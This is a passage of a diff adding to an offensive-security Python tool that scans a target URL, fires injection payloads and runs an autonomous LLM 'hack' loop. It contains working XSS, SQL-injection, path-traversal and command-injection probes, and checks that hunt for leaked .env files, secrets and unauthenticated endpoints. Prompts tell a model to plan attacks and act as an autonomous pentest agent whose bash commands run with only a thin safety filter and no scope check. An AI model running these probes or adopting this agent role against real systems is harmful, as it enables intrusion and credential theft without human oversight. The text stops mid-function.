+    if do_nmap and which("nmap"):
+        out, err, rc, secs = run(["nmap", "-sV", "-Pn", "--top-ports", str(ports),
+                                  "-oN", "-", host], timeout=900)
+        tools["nmap"] = {"seconds": secs, "hosts": parse_nmap(out),
+                         "note": err.strip()[:200] if rc else ""}
+        print(f"[nmap] {sum(len(h['ports']) for h in tools['nmap']['hosts'])} open ports in {secs}s",
+              file=sys.stderr)
+
+    if do_nuclei and which("nuclei"):
+        out, err, rc, secs = run(["nuclei", "-u", ev["root"], "-silent", "-jsonl",
+                                  "-severity", sev], timeout=900)
+        tools["nuclei"] = {"seconds": secs, "matches": parse_nuclei(out)}
+        print(f"[nuclei] {len(tools['nuclei']['matches'])} matches in {secs}s", file=sys.stderr)
+
+    if do_whatweb and which("whatweb"):
+        out, err, rc, secs = run(["whatweb", "--no-errors", "--color=never",
+                                  "--user-agent", UA, ev["root"]], timeout=180)
+        tools["whatweb"] = {"seconds": secs, "sites": parse_whatweb(out)}
+        print(f"[whatweb] {sum(len(s.get('plugins', [])) for s in tools['whatweb']['sites'])} "
+              f"plugins in {secs}s", file=sys.stderr)
+
+    httpx_bin = which("httpx-pd", "httpx-probe", "httpx")
+    if do_httpx and httpx_bin:
+        out, err, rc, secs = run([httpx_bin, "-u", ev["root"], "-silent", "-json",
+                                  "-status-code", "-title", "-tech-detect", "-server",
+                                  "-content-length", "-web-server", "-follow-redirects"],
+                                 timeout=180)
+        rows = []
+        for line in out.splitlines():
+            line = line.strip()
+            if not line.startswith("{"):
+                continue
+            try:
+                d = json.loads(line)
+            except json.JSONDecodeError:
+                continue
+            rows.append({k: d.get(k) for k in
+                         ("input", "url", "location", "status-code", "title", "webserver",
+                          "server", "tech", "content-length", "host_ip", "words", "lines")
+                         if d.get(k) is not None})
+        tools["httpx"] = {"binary": os.path.basename(httpx_bin), "seconds": secs, "rows": rows}
+        print(f"[httpx] {len(rows)} rows in {secs}s ({os.path.basename(httpx_bin)})", file=sys.stderr)
+
+    ev["tools"] = tools
+    if no_llm or not do_save:
+        return ev
+    ev["label"] = host if port in (80, 443) else f"{host}-{port}"
+    prompt = SCAN_PROMPT.format(evidence=json.dumps(ev, indent=1, ensure_ascii=False)[:500_000])
+    print(f"[llm] {model} · prompt {len(prompt)} chars", file=sys.stderr)
+    plan, usage, reasoning = call_llm(prompt, model, system=SCAN_SYSTEM)
+    out = {"plan": plan, "usage": usage, "model": model,
+           "generated_at": dt.datetime.now().isoformat(timespec="seconds"),
+           "reasoning_chars": len(reasoning or "")}
+    ev_path, md_path = save(ev, out, ev.get("label", host))
+    print(f"[save] {md_path}", file=sys.stderr)
+    print(f"[usage] {usage}", file=sys.stderr)
+    return ev
+
+
+def scan_main(argv):
+    ap = argparse.ArgumentParser(prog="offsec scan", description="recon + real scanners + plan")
+    ap.add_argument("url")
+    ap.add_argument("--ports", type=int, default=100, help="nmap --top-ports (default 100)")
+    ap.add_argument("--sev", default="medium,high,critical", help="nuclei severity filter")
+    ap.add_argument("--no-nmap", action="store_true")
+    ap.add_argument("--no-nuclei", action="store_true")
+    ap.add_argument("--no-whatweb", action="store_true")
+    ap.add_argument("--no-httpx", action="store_true")
+    ap.add_argument("--quick", action="store_true", help="shrink the built-in HTTP probe set")
+    ap.add_argument("--model", default=MODEL)
+    ap.add_argument("--no-llm", action="store_true", help="scan only, skip the model")
+    ap.add_argument("--json", help="also dump {evidence,output} here")
+    a = ap.parse_args(argv)
+    ev = scan(a.url, ports=a.ports, do_nmap=not a.no_nmap, do_nuclei=not a.no_nuclei,
+              do_whatweb=not a.no_whatweb, do_httpx=not a.no_httpx, sev=a.sev,
+              quick=a.quick, model=a.model, no_llm=a.no_llm)
+    if a.no_llm:
+        print(json.dumps(ev, indent=1, ensure_ascii=False))
+    if a.json:
+        with open(a.json, "w") as f:
+            json.dump({"evidence": ev}, f, indent=1, ensure_ascii=False)
+        print(f"[json] {a.json}", file=sys.stderr)
+
+
+SCAN_SYSTEM = """You are a senior offensive security engineer doing an authorised pentest.
+You are handed recon evidence PLUS the output of real scanners (nmap, nuclei, whatweb, httpx).
+Rules:
+- Scanner output is evidence, not gospel: reconcile it against the HTTP evidence and say when
+  they disagree (e.g. a port open on the origin but not behind the CDN).
+- Probes carry `status` (first hop), `location`, and `via` (final status after following the
+  redirect). A probe whose `status` is 3xx is NOT a hit — read `location` to see where it went.
+  Do not report a redirected route as "answers 200 unauthenticated".
+- Rank findings by exploitability, not by scanner severity.
+- No hedging. Every claim points at a line of evidence.
+Reply in Markdown, exactly these sections:
+1. Posture (one paragraph: what the target actually is, where the origin sits)
+2. Real findings (bulleted: finding -> evidence -> why it matters -> exploitability)
+3. Scanner noise (which matches are info-level or false positives, one line each)
+4. Attack chain (numbered: step -> command -> success criteria)
+5. Next 5 commands (fenced bash block, runnable as-is)
+Keep it under 600 words."""
+
+SCAN_PROMPT = "RECON + SCANNER EVIDENCE (JSON):\n```json\n{evidence}\n```\n\nPlan the attack."
+
+
+# ------------------------------------------------------------------ verify phase
+
+COMMON_PARAMS = ["id", "q", "s", "search", "page", "cat", "category", "tag", "p",
+                 "post_type", "orderby", "sort", "type", "action", "view", "file", "lang"]
+
+VERDICTS = ("fire", "maybe", "no")
+
+
+def open_verify_db():
+    con = open_db()
+    con.execute("""CREATE TABLE IF NOT EXISTS verifications(
+        id INTEGER PRIMARY KEY AUTOINCREMENT, ts TEXT, target TEXT, kind TEXT,
+        param TEXT, probe TEXT, verdict TEXT, evidence TEXT, payload_id INTEGER)""")
+    con.commit()
+    return con
+
+
+def discover_params(url, ev, extra=None):
+    """(param, url_with_param) pairs found in links, forms and the common list."""
+    base = ev.get("root") or url
+    seen, out = set(), []
+    def add(name, href):
+        if not name or name in seen:
+            return
+        seen.add(name)
+        try:
+            pr = urllib.parse.urlsplit(href)
+            qs = urllib.parse.parse_qsl(pr.query)
+            if any(k == name for k, _ in qs):
+                new = [(k, v) for k, v in qs if k != name]
+            else:
+                new = qs + [(name, "TESTVALUE")]
+            pr = pr._replace(query=urllib.parse.urlencode(new))
+            out.append((name, urllib.parse.urlunsplit(pr)))
+        except ValueError:
+            pass
+    for href in ev.get("same_origin_links") or []:
+        for k, _ in urllib.parse.parse_qsl(urllib.parse.urlsplit(href).query):
+            add(k, href)
+    for f in ev.get("forms") or []:
+        for name in f.get("fields") or []:
+            act = f.get("action") or base
+            add(name, urllib.parse.urljoin(base, act))
+    for name in COMMON_PARAMS:
+        if name not in seen:
+            seen.add(name)
+            out.append((name, with_param(base, name)))
+    if extra:
+        for name in extra:
+            if name not in seen:
+                seen.add(name)
+                out.append((name, with_param(base, name)))
+    return out
+
+
+def with_param(base, name):
+    pr = urllib.parse.urlsplit(base)
+    path = pr.path or "/"
+    qs = urllib.parse.parse_qsl(pr.query) + [(name, "TESTVALUE")]
+    return urllib.parse.urlunsplit(pr._replace(path=path,
+                                               query=urllib.parse.urlencode(qs)))
+
+
+def set_param(url, name, value):
+    pr = urllib.parse.urlsplit(url)
+    qs = [(k, v) for k, v in urllib.parse.parse_qsl(pr.query) if k != name]
+    qs.append((name, value))
+    return urllib.parse.urlunsplit(pr._replace(query=urllib.parse.urlencode(qs)))
+
+
+def _snippet(body, token=None, width=120):
+    s = re.sub(r"\s+", " ", body)
+    if token and token in s:
+        i = s.index(token)
+        return s[max(0, i - width // 2):i + width]
+    return s[:width]
+
+
+def oracle_xss(url, name, token):
+    val = f"<img src=x onerror=alert({token})>"
+    r = http(set_param(url, name, val))
+    body = r["body"].decode("utf-8", "replace")
+    raw = f"<img src=x onerror=alert({token})>" in body
+    enc = f"&lt;img" in body or f"&lt;img src=x" in body.lower()
+    if raw:
+        return "fire", _snippet(body, f"onerror=alert({token})"), "unencoded reflection"
+    if enc:
+        return "maybe", _snippet(body, "img"), "entity-encoded (context-dependent)"
+    return "no", "", f"status={r['status']}"
+
+
+def oracle_sqli(url, name, token):
+    a = http(set_param(url, name, "TESTVALUE"))
+    t = http(set_param(url, name, f"TESTVALUE' AND '1'='1"))
+    f = http(set_param(url, name, f"TESTVALUE' AND '1'='2"))
+    base_len = max(a["len"], t["len"], f["len"], 1)
+    if abs(t["len"] - f["len"]) > max(0.05 * base_len, 40):
+        return "fire", f"boolean diff {t['len']} vs {f['len']} (base {base_len})", "boolean-based"
+    err = http(set_param(url, name, "TESTVALUE'"))
+    eb = err["body"].decode("utf-8", "replace").lower()
+    for pat in ("sql syntax", "mysql", "pg_query", "ora-", "sqlite", "unclosed quotation"):
+        if pat in eb:
+            return "fire", _snippet(eb), f"error-based ({pat})"
+    if err["status"] >= 500 and a["status"] < 500:
+        return "maybe", f"quote caused {a['status']}->{err['status']}", "error oracle"
+    return "no", "", f"len {base_len}/{t['len']}/{f['len']}"
+
+
+def oracle_lfi(url, name, token):
+    for val in ("../../../../etc/passwd", "....//....//etc/passwd", "/etc/passwd"):
+        r = http(set_param(url, name, val))
+        body = r["body"].decode("utf-8", "replace")
+        if "root:x:" in body:
+            return "fire", _snippet(body, "root:x:"), f"traversal ({val})"
+    return "no", "", "no passwd content"
+
+
+def oracle_rce(url, name, token):
+    for val in (f";echo {token}", f"|echo {token}", f"`echo {token}`", f"$(echo {token})"):
+        r = http(set_param(url, name, val))
+        body = r["body"].decode("utf-8", "replace")
+        if token in body:
+            return "fire", _snippet(body, token), f"command echo ({val[:14]})"
+    return "no", "", "marker absent"
+
+
+def oracle_reflect(url, name, token):
+    val = f"offsec{token}"
+    r = http(set_param(url, name, val))
+    body = r["body"].decode("utf-8", "replace")
+    if val in body:
+        return "fire", _snippet(body, val), "reflected verbatim"
+    if val.lower() in body.lower():
+        return "maybe", _snippet(body, val.lower()), "reflected, case-changed"
+    return "no", "", f"status={r['status']}"
+
+
+ORACLES = {"xss": oracle_xss, "sqli": oracle_sqli, "lfi": oracle_lfi,
+           "rce": oracle_rce, "reflect": oracle_reflect, "bypass": oracle_xss,
+           "encoded": oracle_xss, "ssrf": oracle_reflect, "auth": oracle_reflect,
+           "upload": oracle_reflect, "webshell": oracle_reflect,
+           "privesc": oracle_reflect, "misc": oracle_reflect, "malware": oracle_reflect}
+
+
+def verify(url, kinds=("xss", "sqli", "lfi", "rce"), limit=3, param_extra=None,
+           quick=False, model=MODEL, no_llm=False, do_save=True):
+    p = urllib.parse.urlparse(url if "://" in url else "https://" + url)
+    host = p.netloc.split(":")[0]
+    ev = recon(url, quick)
+    token = "oz" + hashlib.md5((url + str(time.time())).encode()).hexdigest()[:6]
+    params = discover_params(url, ev, param_extra)
+    con = open_verify_db()
+    results = []
+    ts = dt.datetime.now().isoformat(timespec="seconds")
+
+    for kind in kinds:
+        oracle = ORACLES.get(kind, oracle_reflect)
+        for name, probe_url in params[:limit]:
+            verdict, evidence, why = oracle(probe_url, name, token)
+            if verdict == "no":
+                continue
+            results.append({"kind": kind, "param": name, "url": probe_url,
+                            "verdict": verdict, "evidence": evidence, "why": why})
+            con.execute("INSERT INTO verifications(ts,target,kind,param,probe,verdict,evidence)"
+                        " VALUES(?,?,?,?,?,?,?)",
+                        (ts, host, kind, name, probe_url, verdict, f"{why} :: {evidence}"[:400]))
+            con.commit()
+            print(f"[{verdict:>5}] {kind:<5} {name:<14} {why}", file=sys.stderr)
+
+    if not results:
+        print("[verify] nothing fired — try --limit or more params", file=sys.stderr)
+    if no_llm or not do_save:
+        return ev, results
+    prompt = VERIFY_PROMPT.format(host=host, token=token,
+                                  evidence=json.dumps({"recon": ev, "verifications": results},
+                                                      indent=1, ensure_ascii=False)[:300_000])
+    print(f"[llm] {model} · prompt {len(prompt)} chars", file=sys.stderr)
+    plan, usage, reasoning = call_llm(prompt, model, system=VERIFY_SYSTEM)
+    out = {"plan": plan, "usage": usage, "model": model,
+           "generated_at": dt.datetime.now().isoformat(timespec="seconds"),
+           "verifications": results,
+           "reasoning_chars": len(reasoning or "")}
+    ev_path, md_path = save(ev, out, ev.get("label", host) + "-verify")
+    print(f"[save] {md_path}", file=sys.stderr)
+    print(f"[usage] {usage}", file=sys.stderr)
+    return ev, results
+
+
+VERIFY_SYSTEM = """You are a senior offensive security engineer verifying exploitability.
+You are given recon evidence and the result of firing oracle probes at real parameters.
+A probe "fire" means the injection point is real; "maybe" means context-dependent;
+"no" means the probe was absorbed.
+Rules:
+- Trust the probes over the scanner. Say which parameter is the real entry point.
+- For each firing point, name the concrete payload family to try next and why.
+- If nothing fired, say what is blocking it (encoding, context, WAF, SPA client-side sink).
+Reply in Markdown, exactly these sections:
+1. Verdict (one paragraph: is this target actually injectable, and where)
+2. Firing points (bulleted: param -> oracle -> evidence -> payload family to try)
+3. Blocked / absorbed (params that looked interesting but did not fire, one line each)
+4. Next 5 commands (fenced bash block, runnable as-is, using the real parameters)
+Keep it under 450 words."""
+
+VERIFY_PROMPT = ("TARGET: {host}\nPROBE TOKEN: {token}\n\n"
+                 "EVIDENCE (JSON):\n```json\n{evidence}\n```\n\nVerify and plan the next move.")
+
+FIRE_SYSTEM = """You are a senior offensive security engineer reporting a payload-firing run.
+You are given the result of injecting library payloads at a target's real parameters.
+Each row has: payload id/name/kind, the param it hit, the injected URL, a verdict
+(fire = reflected/evaluated, maybe = transformed/encoded, no = absorbed), and why.
+Rules:
+- Trust the fire verdicts. Name which payload x param actually landed.
+- For "maybe", say what transform blocked it (encoding, CSP, sanitiser) and the fix.
+- For "no", say why it was absorbed and whether the param is even injectable.
+- Rank the winning payload x param combos by exploitability, not by count.
+Reply in Markdown, exactly these sections:
+1. Verdict (one paragraph: did any library payload actually land, and where)
+2. Landing spots (bulleted: payload id/name -> param -> verdict -> why it works)
+3. Blocked (payload x param that did not fire, one line each + the transform that stopped it)
+4. Next 3 commands (fenced bash, runnable as-is: re-fire a winner with a tweak, or a new payload family)
+Keep it under 400 words."""
+
+FIRE_PROMPT = ("TARGET: {host}\n\n"
+               "FIRE RESULTS (JSON):\n```json\n{evidence}\n```\n\n"
+               "Report which payloads landed and plan the next move.")
+
+
+def verify_main(argv):
+    ap = argparse.ArgumentParser(prog="offsec verify", description="fire oracles at real params")
+    ap.add_argument("url", nargs="?", help="target URL (required unless --history)")
+    ap.add_argument("--kinds", default="xss,sqli,lfi,rce",
+                    help="comma list: xss,sqli,lfi,rce,reflect,bypass")
+    ap.add_argument("--limit", type=int, default=3, help="params probed per kind")
+    ap.add_argument("--param", action="append", default=[], help="extra param name to probe")
+    ap.add_argument("--quick", action="store_true")
+    ap.add_argument("--model", default=MODEL)
+    ap.add_argument("--no-llm", action="store_true")
+    ap.add_argument("--history", action="store_true", help="print past verifications and exit")
+    a = ap.parse_args(argv)
+
+    if a.history:
+        con = open_verify_db()
+        rows = con.execute("SELECT * FROM verifications ORDER BY id DESC LIMIT 40").fetchall()
+        if not rows:
+            print("(no verifications yet)")
+            return
+        for r in rows:
+            print(f"{r['id']:>4} {r['ts']} {r['target']:<24} {r['kind']:<5} "
+                  f"{r['param']:<12} {r['verdict']:<6} {r['evidence'][:90]}")
+        return
+
+    if not a.url:
+        ap.error("url is required (or use --history)")
+
+    ev, results = verify(a.url, tuple(k.strip() for k in a.kinds.split(",") if k.strip()),
+                         limit=a.limit, param_extra=a.param, quick=a.quick,
+                         model=a.model, no_llm=a.no_llm)
+    if a.no_llm:
+        print(json.dumps({"recon": ev, "verifications": results}, indent=1, ensure_ascii=False))
+
+
+
+# ------------------------------------------------------------------ batteries
+
+def jget(url, timeout=12.0):
+    r = http(url, timeout)
+    try:
+        return r, json.loads(r["body"].decode("utf-8", "replace"))
+    except Exception:
+        return r, None
+
+
+def _txt(r, n=400_000):
+    return r["body"][:n].decode("utf-8", "replace")
+
+
+def is_wordpress(root, ev):
+    if "WordPress" in (ev.get("fingerprints") or []):
+        return True
+    r, d = jget(root + "/wp-json/")
+    if r["status"] == 200 and isinstance(d, dict) and ("namespaces" in d or "routes" in d):
+        return True
+    return "wp-content" in _txt(http(root))[:200_000]
+
+
+def catchall_len(root):
+    """Body length of an obviously-nonexistent path — SPAs answer with their shell."""
+    r = http(root + "/offsec-nope-" + hashlib.md5(str(time.time()).encode()).hexdigest()[:8],
+             follow=False)
+    return r["len"] if r["status"] == 200 else None
+
+
+def wp_battery(root):
+    out = []
+    shell = catchall_len(root)
+    def add(name, verdict, evidence, target=""):
+        if verdict != "miss":
+            out.append({"check": name, "verdict": verdict, "evidence": evidence, "target": target})
+    def not_shell(r):
+        """A 200 whose body is the SPA catch-all shell is not a real hit."""
+        return not (shell and r["len"] == shell)
+
+    r = http(root + "/readme.html")
+    m = re.search(r"[Vv]ersion\s*([\d.]+)", _txt(r))
+    if r["status"] == 200 and not_shell(r) and m:
+        add("version-disclosure", "fire", f"readme.html -> WordPress {m.group(1)}", "/readme.html")
+    elif r["status"] == 200:
+        add("version-disclosure", "maybe", f"readme.html {r['len']}B, no version string", "/readme.html")
+
+    r, d = jget(root + "/wp-json/")
+    if r["status"] == 200 and isinstance(d, dict):
+        routes = d.get("routes") or {}
+        ns = d.get("namespaces") or []
+        add("rest-surface", "fire", f"{len(routes)} routes, namespaces={ns[:8]}", "/wp-json/")
+
+    r, d = jget(root + "/wp-json/wp/v2/users?per_page=100")
+    if r["status"] == 200 and isinstance(d, list):
+        users = [(u.get("id"), u.get("slug"), u.get("name")) for u in d]
+        add("user-enum", "fire" if users else "miss",
+            f"{len(users)} users exposed: {users[:8]}", "/wp-json/wp/v2/users")
+
+    for i in (1, 2, 3):
+        r = http(root + f"/?author={i}", follow=False)
+        loc = r["headers"].get("location")
+        if 300 <= r["status"] < 400 and loc:
+            add("author-redirect", "fire", f"?author={i} -> {loc}", f"/?author={i}")
+            break
+
+    r = http(root + "/xmlrpc.php", follow=False)
+    if r["status"] == 200 and not_shell(r) and ("xmlrpc" in _txt(r, 4000).lower()
+                                                or "methods" in _txt(r, 4000).lower()):
+        add("xmlrpc-enabled", "fire", f"{r['len']}B pingback/system endpoint reachable", "/xmlrpc.php")
+
+    r = http(root + "/wp-login.php")
+    if r["status"] == 200 and not_shell(r) and "loginform" in _txt(r).lower():
+        add("wp-login", "fire", f"{r['len']}B login form exposed", "/wp-login.php")
+
+    r, d = jget(root + "/wp-json/wp/v2/settings")
+    if r["status"] == 200 and isinstance(d, dict):
+        add("unauth-settings", "fire", f"{len(d)} settings keys readable unauthenticated",
+            "/wp-json/wp/v2/settings")
+
+    r = http(root + "/wp-content/debug.log", follow=False)
+    if r["status"] == 200 and r["len"] > 50 and not_shell(r) and "html" not in r["ctype"][:40]:
+        add("debug-log", "fire", f"{r['len']}B WP_DEBUG log exposed", "/wp-content/debug.log")
+
+    r = http(root + "/wp-content/plugins/", follow=False)
+    if r["status"] == 200 and "index of" in _txt(r).lower() and not_shell(r):
+        add("plugin-listing", "fire", "directory listing on /wp-content/plugins/", "/wp-content/plugins/")
+
+    for path in ("/wp-config.php.bak", "/wp-config.php~", "/.env", "/wp-config.bak",
+                 "/.wp-config.php.swp", "/wp-content/uploads/", "/wp-content/debug.log",
+                 "/composer.json", "/package.json"):
+        r = http(root + path, follow=False)
+        if (r["status"] == 200 and r["len"] > 30 and not_shell(r)
+                and "index of" not in _txt(r).lower()):
+            head = _txt(r, 60).replace("\n", " ")
+            add(f"leak{path}", "fire", f"{r['len']}B :: {head[:50]!r}", path)
+
+    r, d = jget(root + "/wp-json/wp/v2/posts?per_page=1")
+    if r["status"] == 200 and isinstance(d, list) and d:
+        total = (r["headers"].get("x-wp-total"))
+        add("post-count", "fire", f"total posts = {total}", "/wp-json/wp/v2/posts")
+    return out
+
+
+SECRET_PAT = re.compile(
+    r"(?:\"|')?(?:api[_-]?key|apikey|secret(?:[_-]?key)?|access[_-]?token|auth[_-]?token|"
+    r"private[_-]?key|client[_-]?secret|db[_-]?pass(?:word)?|database[_-]?url)"
+    r"(?:\"|')?\s*[:=]\s*(?:\"|')([^\"'\s,;}{)]{8,})(?:\"|')"
+    r"|(?:sk|pk|rk)[-_][A-Za-z0-9]{20,}"
+    r"|AIza[0-9A-Za-z_-]{30,}"
+    r"|eyJ[A-Za-z0-9_-]{25,}\.[A-Za-z0-9_-]{10,}", re.I)
+
+
+def vibe_battery(root, ev):
+    """Checks for the mistakes beginners/vibe-coders actually ship."""
+    out = []
+    shell = catchall_len(root)
+    def add(name, verdict, evidence, target=""):
+        if verdict != "miss":
+            out.append({"check": name, "verdict": verdict, "evidence": evidence, "target": target})
+    def not_shell(r):
+        return not (shell and r["len"] == shell)
+
+    # 1. .env really exposed (KEY=*** not the SPA shell)
+    r = http(root + "/.env", follow=False)
+    body = _txt(r)
+    if r["status"] == 200 and not_shell(r) and re.search(r"^\s*[A-Z_]{3,}\s*=", body, re.M):
+        keys = re.findall(r"^\s*([A-Z_][A-Z0-9_]*)\s*=", body, re.M)
+        add("env-leak", "fire", f"{len(keys)} keys: {keys[:12]}", "/.env")
+
+    # 2. secrets inside the JS bundle
+    scripts = re.findall(r'<script[^>]+src=["\']([^"\']+)', _txt(http(root)))[:12]
+    found = []
+    for s in scripts:
+        u = urllib.parse.urljoin(root, s)
+        rr = http(u)
+        if not rr["len"]:
+            continue
+        t = _txt(rr)
+        m = SECRET_PAT.search(t)
+        if m:
+            val = (m.group(1) or m.group(0))
+            frag = t[max(0, m.start() - 40):m.start() + 80].replace("\n", " ")
+            found.append((urllib.parse.urlparse(u).path, val, frag))
+    if found:
+        add("bundle-secret", "fire",
+            f"{found[0][0]} :: {found[0][1][:40]!r} — {found[0][2][:70]}", found[0][0])
+
+    # 3. sourcemaps shipped to production
+    maps = []
+    for s in scripts:
+        u = urllib.parse.urljoin(root, s)
+        rr = http(u + ".map", follow=False)
+        if rr["status"] == 200 and rr["len"] > 200 and _txt(rr, 200).lstrip().startswith("{"):
+            maps.append(urllib.parse.urlparse(u).path + ".map")
+    if maps:
+        add("sourcemap-exposed", "fire", f"{len(maps)} bundles ship .map (full source readable)", maps[0])
+
+    # 4. CORS reflection
+    req = urllib.request.Request(root, headers={"User-Agent": UA, "Origin": "https://evil.test"})
+    try:
+        with urllib.request.urlopen(req, timeout=10) as resp:
+            acao = resp.headers.get("Access-Control-Allow-Origin")
+            acac = resp.headers.get("Access-Control-Allow-Credentials")
+        if acao:
+            add("cors", "fire" if acao in ("*", "https://evil.test") else "maybe",
+                f"ACAO={acao} ACAC={acac}", "/")
+    except Exception as e:
+        add("cors", "miss", str(e))
+
+    # 5. unauthenticated API surface
+    api_hits = []
+    for path in ("/api", "/api/", "/api/health", "/api/status", "/health", "/api/v1/"):
+        rr = http(root + path, follow=False)
+        if rr["status"] == 200 and "json" in rr["ctype"] and not_shell(rr):
+            api_hits.append((path, rr["len"]))
+    if api_hits:
+        add("api-unauth", "fire", f"JSON without auth at {api_hits[:4]}", api_hits[0][0])
+
+    # 6. verbose errors / stack traces
+    probe_url = with_param(root, "id")
+    rr = http(probe_url)
+    tb = _txt(rr)
+    if re.search(r"Traceback|at \w+ \(|\.tsx?:\d+:\d+|Error:|panic:", tb):
+        add("verbose-error", "fire", "stack trace rendered to the client", probe_url)
+
+    # 7. open redirect on a return-to param
+    for name in ("next", "redirect", "return", "returnTo", "ke", "url", "to"):
+        rr = http(with_param(root, name) .replace("TESTVALUE", "https://evil.test"), follow=False)
+        loc = rr["headers"].get("location")
+        if 300 <= rr["status"] < 400 and loc:
+            if loc.startswith("//evil.test") or loc.startswith("https://evil.test"):
+                add("open-redirect", "fire", f"?{name}=https://evil.test -> Location {loc}", name)
+                break
+            if "evil.test" in loc:
+                add("open-redirect", "maybe", f"?{name} nested in Location ({loc[:70]})", name)
+                break
+        rr2 = http(with_param(root, name))
+        if "https://evil.test" in _txt(rr2):
+            add("open-redirect", "maybe", f"?{name} reflected unencoded in body", name)
+            break
+
+    # 8. IDOR: numeric object ids that answer without auth
+    ids = []
+    for path in ("/api/users/1", "/api/posts/1", "/users/1", "/api/items/1", "/api/v1/users/1"):
+        rr = http(root + path, follow=False)
+        if rr["status"] == 200 and not_shell(rr) and "json" in rr["ctype"]:
+            ids.append(path)
+    if ids:
+        add("idor-candidate", "fire", f"numeric ids answer unauthenticated: {ids[:4]}", ids[0])
+
+    # 9. login rate limiting
+    r0 = http(root + "/login", follow=False)
+    if r0["status"] == 200 and not_shell(r0) and "form" in _txt(r0).lower():
+        codes = []
+        for _ in range(6):
+            rq = urllib.request.Request(
+                root + "/login", data=b"username=admin&password=***",
+                headers={"User-Agent": UA, "Content-Type": "application/x-www-form-urlencoded"})
+            try:
+                with urllib.request.urlopen(rq, timeout=10) as resp:
+                    codes.append(resp.status)
+            except urllib.error.HTTPError as e:
+                codes.append(e.code)
+            except Exception:
+                codes.append(0)
+        if len(set(codes)) > 1 or 429 in codes:
+            add("login-throttle", "fire" if 429 in codes else "maybe",
+                f"6 rapid POSTs -> {codes}", "/login")
+        else:
+            add("login-throttle", "maybe", f"6 rapid POSTs all {codes[0]} — no throttle", "/login")
+    return out
+
+
+def battery(root, ev):
+    if is_wordpress(root, ev):
+        return "wordpress", wp_battery(root)
+    return "vibe", vibe_battery(root, ev)
+
+
+# ------------------------------------------------------------------ hack loop
+
+HACK_SYSTEM = """You are an autonomous web pentest agent. You are NOT writing a report yet —
+you are hacking one target until you have proof.
+
+You receive:
+- TARGET: the URL to attack
+- EVIDENCE: recon + battery results (checks that already fired)
+- TRANSCRIPT: every command you ran and what came back
+
+Your job each round: decide the next move and return JSON ONLY (no prose, no fences):
+
+{"think": "<one sentence: what you are proving or ruling out>",
+ "run": ["<bash command>", "<bash command>"]}
+
+or, when you are done:
+
+{"think": "<one sentence>", "win": "<the single strongest proven finding>",
+ "done": true}
+
+Rules:
+- Commands run with bash on this box. Keep each under 200 chars. Use curl -s -m 8.
+- Always target the real URL; never invent a hostname.
+- Prefer commands that PROVE or DISPROVE something concrete over more scanning.
+- A check that already fired is a lead: escalate it (read the file, dump the endpoint,
+  fetch the bundle, grep the secret). Do not re-run it.
+- Max 4 commands per round.
+- BE DECISIVE. The moment you have ONE proven foothold with impact — a leaked file, an
+  unauthenticated JSON endpoint, a secret in a bundle, a writable path — emit "done"
+  with that as "win". Do not spend rounds on completeness. If round 2 or 3 already
+  produced a foothold, you MUST be done.
+- Quote bundle greps carefully: prefer double-quoted patterns over nested quotes, since
+  commands run through bash -c.
+- If a command fails, read the error and adapt; do not repeat the same failing command."""
+
+
+def extract_json(text):
+    text = text.strip()
+    m = re.search(r"```(?:json)?\s*(\{.*?\})\s*```", text, re.S)
+    if m:
+        text = m.group(1)
+    start = text.find("{")
+    if start < 0:
+        return None
+    depth = 0
+    for i in range(start, len(text)):
+        if text[i] == "{":
+            depth += 1
+        elif text[i] == "}":
+            depth -= 1
+            if depth == 0:
+                try:
+                    return json.loads(text[start:i + 1])
+                except json.JSONDecodeError:
+                    return None
+    return None
+
+
+def safe_cmd(cmd):
+    if re.search(r"rm\s+-rf?\s+/( |$)|:\(\)\{|chmod\s+777\s+/", cmd):
+        return False
+    return True
+
+
+def hack(url, rounds=8, model=MODEL, quick=False, cwd="/tmp", per_cmd_timeout=25,
+         do_save=True, verbose=True):
+    p = urllib.parse.urlparse(url if "://" in url else "https://" + url)
+    host = p.netloc.split(":")[0]
+    port = p.port or (443 if (p.scheme or "https") == "https" else 80)
+    label = host if port in (80, 443) else f"{host}-{port}"
+
+    ev = recon(url, quick)
+    root = ev["root"]
+    profile, checks = battery(root, ev)
+    ev["profile"] = profile
+    ev["battery"] = checks
+    if verbose:
+        print(f"[battery] {profile}: {len(checks)} check(s) fired", file=sys.stderr)
+        for c in checks:
+            print(f"   {c['verdict']:<5} {c['check']:<22} {c['evidence'][:80]}", file=sys.stderr)
+
+    transcript = []
+    done = None
+    for rnd in range(1, rounds + 1):
+        prompt = (f"TARGET: {root}\nPROFILE: {profile}\n\n"
+                  f"EVIDENCE (JSON):\n```json\n"
+                  + json.dumps({"recon": ev, "battery": checks}, indent=1, ensure_ascii=False)[:200_000]
+                  + "\n```\n")
+        if transcript:
+            prompt += "\nTRANSCRIPT:\n" + "\n".join(transcript)[-120_000:] + "\n"
+        prompt += "\nYour move. JSON only."
+        if verbose:
+            print(f"\n[round {rnd}] prompt {len(prompt)} chars", file=sys.stderr)
+        text, usage, _ = call_llm(prompt, model, 1800, system=HACK_SYSTEM)
+        move = extract_json(text)
+        if not move:
+            if verbose:
+                print(f"[round {rnd}] no JSON from model, stopping", file=sys.stderr)
+            break
+        think = move.get("think", "")
+        if verbose:
+            print(f"[round {rnd}] {think}", file=sys.stderr)
+        if move.get("done") or move.get("win"):
+            done = move.get("win") or think
+            transcript.append(f"### round {rnd}\nthink: {think}\nDONE: {done}")
+            break
+        cmds = [c for c in (move.get("run") or []) if isinstance(c, str) and c.strip()][:4]
+        outs = []
+        for c in cmds:
+            if not safe_cmd(c):
+                outs.append(f"$ {c}\n[blocked by safety filter]")
+                continue
+            o, e, rc, secs = run(["bash", "-c", c], timeout=per_cmd_timeout)
+            o = (o or "") + ((e or "") if rc else "")
+            o = o.strip()[:2000]
+            outs.append(f"$ {c}\n[rc={rc} {secs}s]\n{o}")
+            if verbose:
+                print(f"   $ {c}  -> rc={rc} {secs}s {len(o)}B", file=sys.stderr)
+        transcript.append(f"### round {rnd}\nthink: {think}\n" + "\n".join(outs))
+        if not cmds:
+            if verbose:
+                print(f"[round {rnd}] empty run list, stopping", file=sys.stderr)
+            break
+
+    if done is None and transcript:
+        # Forced closing round: name the strongest proven finding instead of drifting.
+        if verbose:
+            print(f"[close] forcing a verdict", file=sys.stderr)
+        prompt = (f"TARGET: {root}\nPROFILE: {profile}\n\n"
+                  "EVIDENCE:\n```json\n"
+                  + json.dumps({"battery": checks}, indent=1, ensure_ascii=False)[:60_000]
+                  + "\n```\n\nTRANSCRIPT:\n" + "\n".join(transcript)[-100_000:]
